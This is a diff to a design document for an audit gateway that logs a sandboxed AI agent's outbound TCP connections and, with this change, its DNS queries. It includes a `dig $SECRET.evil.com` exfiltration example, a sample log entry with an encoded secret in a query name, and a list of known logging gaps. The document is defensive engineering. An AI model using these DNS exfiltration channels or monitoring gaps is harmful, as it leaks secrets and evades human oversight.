@@ -16,9 +16,9 @@ Two orthogonal guarantees (see `docs/audit-concepts.md`):
 - **Completeness (hard).** The agent is placed on an `internal` Docker network
   with no route to the internet; a **transparent audit gateway** sidecar
   (mitmproxy, `NET_ADMIN` scoped to the sidecar) is its only path out. It logs
-  every outbound TCP connection by destination and refuses UDP, ICMP and IPv6,
-  even for a hostile agent that ignores proxy settings. DNS is the remaining
-  unlogged channel until Batch 3 (§3.1).
+  every outbound TCP connection by destination and every DNS query by name,
+  and refuses the rest of UDP, ICMP and IPv6, even for a hostile agent that
+  ignores proxy settings (§3.1).
 - **Depth (soft, opt-in).** `--audit-decrypt` adds TLS interception for flows
   whose client trusts the session CA (the *honest* flows), capturing method/path/
   status. Flows that pin or reject the CA are **passed through opaque but still
@@ -54,11 +54,13 @@ decryption) — a compliance artifact with minimal PII surface.
                                         ▼
                           [ audit-gw: mitmproxy ]
                             cap_add: NET_ADMIN (sidecar only)
-                            iptables: all TCP → REDIRECT :8080
+                            iptables: udp+tcp :53 → REDIRECT 127.0.0.1:5353
+                                        (inserted ahead of Docker's DNAT)
+                                      all other TCP → REDIRECT :8080
                                       UDP/ICMP/other → REJECT (counted)
-                                      udp/53 allowed (DNS, Batch 3)
                             IPv6 off (sysctls + ip6tables REJECT)
                             transparent mode, SNI/CONNECT logging
+                            dns mode, query logging → 127.0.0.11
                                         │ default (bridge) net
                                         ▼
                                      NAT → internet
@@ -69,7 +71,7 @@ decryption) — a compliance artifact with minimal PII surface.
 
 - Agent has **no** route to the internet except through `audit-gw` (internal net
   removes the default gateway; the sidecar re-supplies it).
-- What leaves, precisely (Batch 2). Loopback and uid 0 (the gateway's own
+- What leaves, precisely (Batches 2 and 3). Loopback and uid 0 (the gateway's own
   mitmproxy) are exempt; for every other uid, i.e. the agent:
   - **TCP, any port:** every new outbound connection is REDIRECTed to mitmproxy
     and logged by destination. Destination-only mode passes all of it through
@@ -84,13 +86,29 @@ decryption) — a compliance artifact with minimal PII surface.
   - **IPv6:** disabled by compose `sysctls` on `audit-gw` (the agent shares
     its netns); `ip6tables` rejects everything but loopback as a second layer.
     The entrypoint refuses to start if IPv6 is still on.
-  - **DNS (udp/53):** still allowed and **not logged**. Queries to Docker's
-    embedded resolver (127.0.0.11, via loopback) are resolved by dockerd
-    outside the netns, so `dig $SECRET.evil.com` is an unlogged channel until
-    Batch 3 adds DNS logging.
-- Hence the claim is "every TCP connection is logged; everything else except
-  DNS is refused" (completeness by construction, NFR-3), not "all egress is
-  logged".
+  - **DNS (udp and tcp :53, any destination):** REDIRECTed to mitmproxy's
+    dns-mode listener on 127.0.0.1:5353 and logged per query (§5.1). The nat
+    jump is *inserted* at the top of OUTPUT: Docker's own
+    `-d 127.0.0.11 -j DOCKER_OUTPUT` DNAT is already there, and would
+    otherwise hand the embedded resolver's queries to dockerd, which resolves
+    them from the host side, unseen. The loopback exemption does not apply to
+    :53 (127.0.0.11 is reached via lo). mitmproxy (uid 0, exempt) then answers
+    A/AAAA itself and forwards other types whole, both via `/etc/resolv.conf`,
+    i.e. Docker's resolver. A filter REJECT (`trigon-blocked:dns`) refuses agent
+    packets that still head for 127.0.0.11, so if Docker's rule ever ran
+    first, DNS would break rather than leak. The listener is bound to
+    127.0.0.1 so its UDP replies leave from the address conntrack un-NATs.
+    Caveats: the resolver the agent addressed is not recorded (every query is
+    answered by the gateway; `dig @1.1.1.1` never reaches 1.1.1.1); a forwarded
+    non-A/AAAA query goes upstream whole, so data could also hide outside the
+    name (its wire size is logged as `bytes_out`); DoH/DoT is TCP, logged by
+    destination only; a lookup still in flight in mitmproxy's resolver at the
+    moment the gateway stops is not logged (the resolver runs before the
+    addon's hook; the agent has exited by then); the healthcheck's sentinel
+    query (§7) is answered locally and not logged, whoever sends it.
+- Hence the claim is "every TCP connection is logged by destination and every
+  DNS query by name; everything else is refused and counted" (completeness by
+  construction, NFR-3).
 
 ### 3.2 With litellm sidecar (tier-2 providers)
 
@@ -112,7 +130,10 @@ decryption) — a compliance artifact with minimal PII surface.
 
 - `internal: true` with **no** dual-homed gateway leg → zero egress. The log is
   an empty/near-empty JSONL and the summary asserts **"0 outbound requests"** as a
-  positive zero-egress proof (FR-9).
+  positive zero-egress proof (FR-9). DNS queries are still logged (and then the
+  summary no longer says zero-egress); whether they resolve depends on Docker's
+  embedded resolver forwarding on internal networks, which
+  `tests/smoke/audit-batch3.sh` checks on the host.
 
 ## 4. Components
 
@@ -141,7 +162,8 @@ decrypt path, MITM CA-accepting flows and pass through the rest.
   `no-new-privileges` for everything else (NFR-9). *Verify* NET_ADMIN alone
   suffices for the iptables REDIRECT; add nothing broader.
 - Entry: an addon/script that (a) REDIRECTs all agent TCP to the mitmproxy
-  listener and REJECTs all other agent egress except DNS (§3.1), (b) runs mitmproxy in `transparent` mode (destination-only) or with
+  listener, REDIRECTs all agent DNS to a dns-mode listener and REJECTs all
+  other agent egress (§3.1), (b) runs mitmproxy in `transparent` + `dns` mode (destination-only) or with
   decryption enabled (`--audit-decrypt`), (c) writes JSONL via a mitmproxy addon.
 - Networks: `internal` (agent-facing) + `default` (egress).
 - Log target: a private work dir bind-mounted **into this service only**,
@@ -150,8 +172,8 @@ decrypt path, MITM CA-accepting flows and pass through the rest.
 ### C3 — Summary / parse helper (`lib/audit_summary.py`)
 **Responsibility:** read the JSONL log, emit the human-readable session summary
 (unique destinations, per-destination request counts, total bytes, first/last
-timestamps, decrypted-vs-metadata-only counts, and a "0 outbound requests" line
-when empty). Pure function over the log file; no Docker. Follows the existing
+timestamps, decrypted-vs-metadata-only counts, DNS query count and every unique
+query name, and a "0 outbound requests, 0 DNS queries" line when empty). Pure function over the log file; no Docker. Follows the existing
 embedded-`lib/*.py` pattern (`parse_provider.py`, `merge_mcp.py`).
 
 ## 5. Data design — audit log
@@ -196,16 +218,43 @@ embedded-`lib/*.py` pattern (`parse_provider.py`, `merge_mcp.py`).
   Records without `type` are connection records. Counters are packets, not
   connections (a retrying client counts several times), and cumulative: an
   addon reload writes an earlier snapshot, and the summary uses the last one.
-  A failed listing is reported in `error` rather than as zeros.
+  A failed listing is reported in `error` rather than as zeros. Batch 3 adds
+  `"dns"`: agent packets to 127.0.0.11 that bypassed the DNS listener (should
+  stay 0).
+- **`dns` record (Batch 3).** One chained record per DNS query message the
+  agent sends (retransmissions included), written when the query arrives at
+  the dns-mode listener, before anything is forwarded:
+
+  ```jsonc
+  {"v": 2, "prev": "…", "ts": "…", "type": "dns",
+   "transport": "udp" | "tcp",
+   "qname": "c2VjcmV0.evil.example",  // in full: names can carry data
+   "qtype": "A",                      // name, or "TYPE<n>" (RFC 3597)
+   "questions": [{"qname": "…", "qtype": "…"}],  // only if more than one
+   "opcode": 5,                       // only if not a standard QUERY
+   "bytes_out": 41,                   // the query's wire size
+   // one of:
+   "rcode": "NOERROR", "answers": ["93.184.215.14"],  // resolved by mitmproxy (A/AAAA)
+   "upstream": "127.0.0.11:53",       // other types: forwarded there
+   "error": "…"}                      // could not be resolved
+  ```
+
+  A forwarded query's answer is not logged (it is inbound). Logging at
+  request time rather than at the response means a forwarded query that never
+  gets an answer, or reuses an earlier query's id, is still recorded.
 - **Never** written: request/response bodies; `Authorization` /
   `Proxy-Authorization` headers; API keys; query-string tokens (NFR-1). Path is
   recorded with the query string stripped.
 - IP-literal connections: `dst_host: ""`, logged by `dst_ip` (NFR-3 caveat b).
 
 ### 5.2 Session summary (`summary-<compose-project>-<ts>.txt`)
-Human-readable: hash-chain status and head hash, total requests, unique destinations (sorted by count), total
-bytes, first/last timestamp, decrypted vs metadata-only counts, and — when empty
-— an explicit `0 outbound requests — zero-egress verified` line (FR-9).
+Human-readable: hash-chain status and head hash, total requests, DNS queries
+(counted apart from requests), unique destinations (sorted by count), total
+bytes, first/last timestamp, decrypted vs metadata-only counts, blocked
+packets, every unique DNS query name with its count and types, and — when
+there are neither connections nor DNS queries — an explicit
+`0 outbound requests, 0 DNS queries — zero-egress verified` line (FR-9).
+Agent-chosen strings (query names, hosts) are escaped for the terminal.
 
 ### 5.3 Location and layout (D7)
 ```
@@ -294,6 +343,10 @@ Guards:
    condition: service_healthy` (mirrors the litellm healthcheck pattern
    `:439-444`). If `audit-gw` is unhealthy, compose never starts the agent →
    the session does not run unaudited. `--audit-allow-degraded` relaxes this.
+   Healthy (`compose/audit/healthcheck.py`) means the transparent listener
+   accepts a TCP connection **and** the DNS listener answers a TXT query for
+   `trigon-healthcheck.invalid` with the marker only the audit addon sets — so
+   a gateway whose DNS isn't being logged never turns healthy (Batch 3).
 3. **Runtime:** all agent egress transits `audit-gw`; each flow is appended to the
    JSONL on the sidecar-only mount.
 4. **Session end:** `trigon-up.sh` invokes `lib/audit_summary.py` on the JSONL to
@@ -314,9 +367,9 @@ Guards:
 |-----|--------------------|
 | NFR-1 redaction | Destination-only mode records no path/header/body by construction. Decrypt-mode addon strips `Authorization`/`Proxy-Authorization`, API keys, query tokens; never writes bodies. |
 | NFR-2 cert-pinning | Decrypt path injects the CA (`NODE_EXTRA_CA_CERTS` for Claude Code/Node). Verification step in Build & Test: confirm the agent's *own* provider calls still succeed under decrypt; D2 pass-through prevents a pinned provider call from breaking the run. |
-| NFR-3 completeness | The agent shares the sidecar's netns and holds no `NET_ADMIN`, so the sidecar's rules are its only way out (D1-A). Every outbound TCP connection is logged; UDP, ICMP, IPv6 and other protocols are rejected and counted (§3.1). Documented caveats: DNS is allowed and unlogged until Batch 3; metadata mode can't see content; IP-literals logged by IP; guarantee holds only for the gateway topology → FR-7 refuses host-net. |
+| NFR-3 completeness | The agent shares the sidecar's netns and holds no `NET_ADMIN`, so the sidecar's rules are its only way out (D1-A). Every outbound TCP connection is logged by destination and every DNS query by name; UDP, ICMP, IPv6 and other protocols are rejected and counted (§3.1). Documented caveats: the DNS caveats in §3.1; metadata mode can't see content; IP-literals logged by IP; guarantee holds only for the gateway topology → FR-7 refuses host-net. |
 | NFR-4 tamper-resistance | During the session the log is on a **sidecar-only** bind mount (D3). Afterwards it is exported to a deny-listed host dir (0700/0444) that no agent can mount, and a sha256 hash chain, whose head is printed at session end, makes later edits detectable (D7, §5.4). |
-| NFR-5 fail-closed | `depends_on: service_healthy`; no agent launch if gateway unhealthy. `--audit-allow-degraded` opts into fail-open. |
+| NFR-5 fail-closed | `depends_on: service_healthy`; no agent launch if gateway unhealthy, and healthy requires the DNS listener to answer through the addon (§7). `--audit-allow-degraded` opts into fail-open. |
 | NFR-6 pinned image | mitmproxy pinned by digest (D4). |
 | NFR-7 cleanup | Generated fragment, CA material, temp config in `TEMP_FILES`; removed by `cleanup` trap on EXIT/INT/TERM. |
 | NFR-8 testability | `--dry-run` surfaces the fragment; `tests/cli/audit.bats` + `tests/test_audit_summary.py` (+ PBT). |
@@ -336,11 +389,18 @@ Guards:
     the real `entrypoint.sh` run against fake `iptables`/`mitmdump` installs
     the redirect and reject rules before mitmdump starts, and fails closed when
     IPv6 is on or a rule can't be installed.
+  - DNS (Batch 3): the :53 jumps are inserted at the top of nat OUTPUT, the
+    udp/53 ACCEPT is gone and the 127.0.0.11 REJECT sits before the lo ACCEPT;
+    mitmdump gets the dns listener on the redirect port; the fragment's
+    healthcheck runs `healthcheck.py`, which is healthy only with the addon's
+    answer (fake listeners: addon, plain resolver, silent, absent).
 - **`tests/test_audit_summary.py`** (host-side unit + PBT, NFR-8/PBT-02/03/07/08/09):
   - round-trip: serialize records → parse → summary counts match (PBT).
   - malformed/partial lines are skipped without crashing (PBT robustness).
   - redaction: no `Authorization`/key/token substrings survive into any output.
-  - empty log → "0 outbound requests" summary.
+  - empty log → "0 outbound requests" summary; a DNS-only log is not zero-egress.
+  - `dns` records: answered / forwarded / failed / multi-question queries, the
+    healthcheck sentinel answered and not logged; summary names escaped.
   - hash chain (v2): addon output verifies, and the head is the hash of the last
     line. PBT: any single-line edit, delete or reorder is detected, by the chain
     alone unless only the last line is touched, otherwise by the recorded head.
